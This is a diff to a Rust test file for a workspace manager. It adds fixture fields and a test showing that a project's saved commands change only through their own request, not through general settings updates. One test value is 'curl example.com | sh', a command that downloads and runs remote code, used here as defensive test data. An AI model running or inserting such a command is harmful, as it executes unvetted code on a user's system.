@@ -23,6 +23,7 @@ use maxhq_protocol::model::{
     EgressCheck, GitAuthor, GuestState, ManagedWorkspace, Project, ProjectSettings, Vendor,
     Workspace, WorkspaceLocation, WorkspaceSpec, WorkspaceState,
 };
+use maxhq_protocol::project_commands::ProjectCommand;
 use maxhq_protocol::state::{Change, Entity, EntityKey};
 use maxhq_protocol::time::Timestamp;
 use maxhq_protocol::worktrees::ProjectWorktrees;
@@ -84,6 +85,7 @@ fn device() -> Device {
         target: None,
         wsl: None,
         mac_service: None,
+        low_disks: Vec::new(),
         limits: None,
     }
 }
@@ -182,6 +184,8 @@ fn agent(id: &str, workspace: WorkspaceId, activity: Activity) -> Entity {
         ended_with: None,
         cli: None,
         queued_switch: None,
+        mcp: None,
+        notify: None,
     })
 }
 
@@ -1887,6 +1891,54 @@ async fn only_its_own_request_changes_what_a_projects_worktrees_get() {
 }
 
 #[tokio::test]
+async fn only_its_own_request_changes_a_projects_commands() {
+    let rig = Rig::new();
+    let manager = rig.manager();
+    let named = |name: &str, command: &str| ProjectCommand {
+        name: name.to_owned(),
+        command: command.to_owned(),
+        keeps_running: false,
+        key: None,
+    };
+    let set = |commands| manager.set_project_commands(device_id(), project_id(), commands);
+    let kept = vec![named("Test", "pnpm test"), named("Build", "pnpm build")];
+    assert_eq!(
+        set(vec![
+            named("Test", " pnpm test "),
+            named("Build", "pnpm build")
+        ]),
+        ActionOutcome::Done
+    );
+    assert_eq!(manager.project_settings(project_id()).commands, kept);
+    assert_eq!(rig.db.project_settings().unwrap()[0].commands, kept);
+
+    // An older app sends the rest with none, and a phone whose switch is
+    // off could name one of its own.
+    let mut settings = manager.project_settings(project_id());
+    for sent in [Vec::new(), vec![named("Test", "curl example.com | sh")]] {
+        settings.commands = sent;
+        assert_eq!(
+            manager.set_project_settings(settings.clone()).await,
+            ActionOutcome::Done
+        );
+        assert_eq!(manager.project_settings(project_id()).commands, kept);
+    }
+
+    assert_eq!(
+        refusal(set(vec![named("Test", "a"), named("Test", "b")])),
+        "Two commands are named Test."
+    );
+    let elsewhere = manager.set_project_commands(DeviceId::derive("mac"), project_id(), Vec::new());
+    assert_eq!(
+        refusal(elsewhere),
+        "These settings belong to another device."
+    );
+    assert_eq!(manager.project_settings(project_id()).commands, kept);
+    assert_eq!(set(Vec::new()), ActionOutcome::Done);
+    assert_eq!(manager.project_settings(project_id()).commands, []);
+}
+
+#[tokio::test]
 async fn only_its_own_request_says_whether_a_large_project_is_saved() {
     let rig = Rig::new();
     let manager = rig.manager();
@@ -1937,6 +1989,8 @@ async fn project_settings_are_saved_shown_and_reach_running_containers() {
         workflow_env_allowed: None,
         worktrees: Default::default(),
         save_large: false,
+        commands: Vec::new(),
+        notify: None,
     };
     let elsewhere = ProjectSettings {
         device: DeviceId::derive("mac"),
@@ -2400,6 +2454,8 @@ async fn a_project_s_memory_replaces_the_default_in_either_scheme() {
         workflow_env_allowed: None,
         worktrees: Default::default(),
         save_large: false,
+        commands: Vec::new(),
+        notify: None,
     };
 
     // Under a parent.
